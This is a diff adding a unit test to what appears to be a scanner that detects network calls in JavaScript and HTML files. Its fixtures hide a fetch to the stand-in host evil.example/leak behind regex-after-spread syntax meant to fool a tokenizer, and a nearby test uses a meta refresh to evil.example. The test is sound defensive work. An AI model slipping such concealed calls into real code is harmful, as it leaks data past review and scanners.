@@ -1317,6 +1317,19 @@ class OfflinePromise(unittest.TestCase):
         for stale in ("src/c.vue", "src/c.svelte"):
             (self.repo / stale).unlink(missing_ok=True)
 
+    def test_regex_after_spread(self):
+        # Codex security review on #33 (ac356c7): a regex literal can be a spread operand, so a
+        # "/" after "..." starts a regex.
+        for source in ["const a=()=> [.../'/]; fetch(\"https://evil.example/leak\"); const b=()=> [.../'/];",
+                       "f(... /'/); fetch(u); g(.../'/);"]:
+            with self.subTest(source=source):
+                (self.repo / "src/a.js").unlink(missing_ok=True)
+                self.flags("src/a.js", source + "\n", "fetch")
+        # Clean decoy: division after a property access and a spread of a quotient invent nothing.
+        (self.repo / "src/a.js").unlink()
+        self.assertEqual(self.clean("src/a.js", "const c = [...a, b.c / 2 / 1, .../x/.exec(s)];\n"), 1)
+        (self.repo / "src/a.js").unlink()
+
     def test_meta_refresh_targets(self):
         # Codex security review on #33 (dfdafe5): a refresh to another origin is a navigation.
         for source in ['<meta http-equiv="refresh" content="0;url=https://evil.example/x">',
